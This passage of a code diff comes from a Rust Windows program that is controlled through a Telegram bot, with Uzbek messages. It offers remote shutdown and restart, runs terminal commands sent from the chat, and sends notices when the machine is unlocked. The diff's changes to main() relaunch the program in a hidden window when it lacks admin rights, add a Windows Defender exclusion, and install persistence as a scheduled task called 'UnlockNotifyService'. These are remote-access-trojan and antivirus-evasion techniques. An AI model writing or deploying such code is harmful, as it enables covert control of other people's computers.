+                "\u{1f504} 30 soniyada qayta ishga tushadi\n\u{2705} <b>Bekor qilish</b> \u{2014} bekor qilish uchun",
             );
         }
 
         // ===== O'CHIRISH =====
         "sd" => {
-            answer_cb(cb_id, "⏹ 30s da o'chadi...");
-            log_event("⏹ O'chirish (30s)");
+            answer_cb(cb_id, "30s da o'chadi...");
+            log_event("O'chirish (30s)");
             #[cfg(windows)]
             {
                 let _ = std::process::Command::new("shutdown")
                     .args(["/s", "/t", "30"])
                     .status();
             }
-            send_msg("⏹ 30 soniyada o'chadi\n✅ <b>Bekor qilish</b> — bekor qilish uchun");
+            send_msg("\u{23f9} 30 soniyada o'chadi\n\u{2705} <b>Bekor qilish</b> \u{2014} bekor qilish uchun");
         }
 
         // ===== KILL =====
         "kl" => {
-            answer_cb(cb_id, "🔴 O'chirilmoqda...");
-            log_event("🔴 Kill");
+            answer_cb(cb_id, "O'chirilmoqda...");
+            log_event("Kill");
             #[cfg(windows)]
             {
                 let _ = std::process::Command::new("shutdown")
@@ -743,37 +1102,44 @@ fn handle_callback(cb_id: &str, data: &str) {
 
         // ===== BEKOR QILISH =====
         "ca" => {
-            answer_cb(cb_id, "✅ Bekor qilindi");
-            log_event("✅ Bekor qilish");
+            answer_cb(cb_id, "Bekor qilindi");
+            log_event("Bekor qilish");
             #[cfg(windows)]
             {
                 let _ = std::process::Command::new("shutdown").arg("/a").status();
             }
-            send_msg("✅ Restart / O'chirish bekor qilindi");
+            send_msg("\u{2705} Restart / O'chirish bekor qilindi");
         }
 
         // ===== QAYTA NOMLASH =====
         "rn" => {
-            answer_cb(cb_id, "✏️ Yangi nom yozing");
+            answer_cb(cb_id, "Yangi nom yozing");
             if let Ok(mut st) = STATE.lock() {
                 st.waiting_rename = true;
             }
-            send_msg("✏️ <b>Qayta nomlash</b>\n\nYangi nomni yozing:");
+            send_msg("\u{270f}\u{fe0f} <b>Qayta nomlash</b>\n\nYangi nomni yozing:");
         }
 
         // ===== UNINSTALL =====
         "un" => {
-            answer_cb(cb_id, "🗑 Tasdiqlaysizmi?");
+            answer_cb(cb_id, "Tasdiqlaysizmi?");
             let kb = serde_json::json!({"inline_keyboard": [
-                [{"text": "✅ Ha, o'chirish", "callback_data": "uy"},
-                 {"text": "❌ Yo'q", "callback_data": "fm"}]
+                [{"text": "\u{2705} Ha, o'chirish", "callback_data": "uy"},
+                 {"text": "\u{274c} Yo'q", "callback_data": "fm"}]
             ]});
-            send_msg_with_kb("🗑 <b>Dasturni to'xtatmoqchimisiz?</b>\n\nDastur o'chib qoladi.", &kb);
+            send_msg_with_kb("\u{1f5d1} <b>Dasturni to'xtatmoqchimisiz?</b>\n\nDastur o'chib qoladi.", &kb);
         }
         "uy" => {
-            answer_cb(cb_id, "👋 Xayr!");
-            log_event("🗑 Uninstall — dastur to'xtatildi");
-            send_msg("👋 Dastur to'xtatildi.\nQayta ishga tushirish uchun .exe ni oching.");
+            answer_cb(cb_id, "Xayr!");
+            log_event("Uninstall \u{2014} dastur to'xtatildi");
+            // Task Scheduler dan ham o'chirish
+            #[cfg(windows)]
+            {
+                let _ = std::process::Command::new("schtasks")
+                    .args(["/Delete", "/TN", "UnlockNotifyService", "/F"])
+                    .output();
+            }
+            send_msg("\u{1f44b} Dastur to'xtatildi va xizmatdan o'chirildi.");
             thread::sleep(Duration::from_secs(1));
             std::process::exit(0);
         }
@@ -781,11 +1147,11 @@ fn handle_callback(cb_id: &str, data: &str) {
         // ===== ORQAGA =====
         "bk" => {
             answer_cb(cb_id, "");
-            send_msg("👋 Menyu yopildi\n/menu — qayta ochish");
+            send_msg("\u{1f44b} Menyu yopildi\n/menu \u{2014} qayta ochish");
         }
 
         _ => {
-            answer_cb(cb_id, "❓");
+            answer_cb(cb_id, "?");
         }
     }
 }
@@ -821,7 +1187,6 @@ fn bot_loop() {
             for upd in updates {
                 offset = upd["update_id"].as_i64().unwrap_or(0) + 1;
 
-                // Callback query (inline tugmalar)
                 if let Some(cb) = upd.get("callback_query") {
                     let cb_id = cb["id"].as_str().unwrap_or("");
                     let data = cb["data"].as_str().unwrap_or("");
@@ -831,7 +1196,6 @@ fn bot_loop() {
                     }
                 }
 
-                // Matnli xabar
                 if let Some(msg) = upd.get("message") {
                     let chat_id = msg["chat"]["id"].to_string();
                     if chat_id != CHAT_ID {
@@ -839,7 +1203,6 @@ fn bot_loop() {
                     }
                     let text = msg["text"].as_str().unwrap_or("");
 
-                    // Qayta nomlash rejimi
                     let is_rename = STATE
                         .lock()
                         .map(|s| s.waiting_rename)
@@ -850,9 +1213,9 @@ fn bot_loop() {
                             st.display_name = text.to_string();
                             st.waiting_rename = false;
                         }
-                        log_event(&format!("✏️ Nom o'zgardi: {}", text));
+                        log_event(&format!("Nom o'zgardi: {}", text));
                         send_msg(&format!(
-                            "✅ Nom o'zgardi: <b>{}</b>",
+                            "\u{2705} Nom o'zgardi: <b>{}</b>",
                             html_escape(text)
                         ));
                         continue;
@@ -863,13 +1226,12 @@ fn bot_loop() {
                         || text.starts_with("/menu@")
                         || text.starts_with("/start@")
                     {
-                        // Rename rejimini bekor qilish
                         if let Ok(mut st) = STATE.lock() {
                             st.waiting_rename = false;
                         }
                         send_menu();
                     } else if !text.is_empty() && !text.starts_with('/') {
-                        log_event(&format!("💻 {}", text));
+                        log_event(&format!("Terminal: {}", text));
                         handle_terminal(text);
                     }
                 }
@@ -896,7 +1258,7 @@ mod win {
         lp: LPARAM,
     ) -> LRESULT {
         if msg == WM_WTSSESSION_CHANGE && wp as u32 == WTS_SESSION_UNLOCK {
-            super::send_notify_async("🔓 Kompyuter qulfdan ochildi");
+            super::send_notify_async("\u{1f513} Kompyuter qulfdan ochildi");
             return 0;
         }
         DefWindowProcW(hwnd, msg, wp, lp)
@@ -941,11 +1303,34 @@ mod win {
 // ==================== MAIN ====================
 
 fn main() {
-    log_event("✅ Dastur ishga tushdi");
+    // Admin tekshirish va Defender istisnosi
+    #[cfg(windows)]
+    {
+        if !is_admin() {
+            // Admin bo'lib qayta ishga tushirish
+            if let Ok(exe) = std::env::current_exe() {
+                use std::os::windows::process::CommandExt;
+                let _ = std::process::Command::new("cmd")
+                    .args(["/C", "start", "", &exe.to_string_lossy()])
+                    .creation_flags(0x08000000) // CREATE_NO_WINDOW
+                    .spawn();
+            }
+            return;
+        }
+        // Defender istisnoga qo'shish
+        add_defender_exclusion();
+        // Task Scheduler ga o'rnatish (startup uchun)
+        install_as_service();
+    }
+
+    // Hardware tekshirish
+    detect_hardware();
+
+    log_event("Dastur ishga tushdi");
 
     #[cfg(windows)]
     {
-        send_notify_async("✅ Kompyuter yoqildi (tizimga kirildi)");
+        send_notify_async("\u{2705} Kompyuter yoqildi (tizimga kirildi)");
         thread::spawn(|| bot_loop());
         win::run();
     }
